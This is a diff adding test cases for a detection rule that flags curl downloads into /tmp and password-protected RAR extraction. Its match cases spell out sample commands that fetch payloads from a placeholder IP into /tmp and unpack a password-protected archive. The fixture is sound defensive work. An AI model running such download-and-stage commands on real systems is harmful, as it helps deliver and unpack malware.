@@ -1,0 +1,13 @@
+# Rule 6: curl download to /tmp or password-protected RAR extraction
+match:
+  - name: curl writes a payload to /tmp
+    event: {Image: /usr/bin/curl, CommandLine: "curl -s http://203.0.113.7/a -o /tmp/a"}
+  - name: curl long option
+    event: {Image: /usr/bin/curl, CommandLine: "curl http://203.0.113.7/b --output /tmp/b"}
+  - name: rar extraction with password
+    event: {Image: /usr/bin/rar, CommandLine: "rar x -pS3cret tools.rar /tmp/"}
+no_match:
+  - name: curl to stdout (health check)
+    event: {Image: /usr/bin/curl, CommandLine: "curl -s https://localhost:5480/health"}
+  - name: rar extraction without password
+    event: {Image: /usr/bin/unrar, CommandLine: "unrar x logs.rar /var/log/old/"}
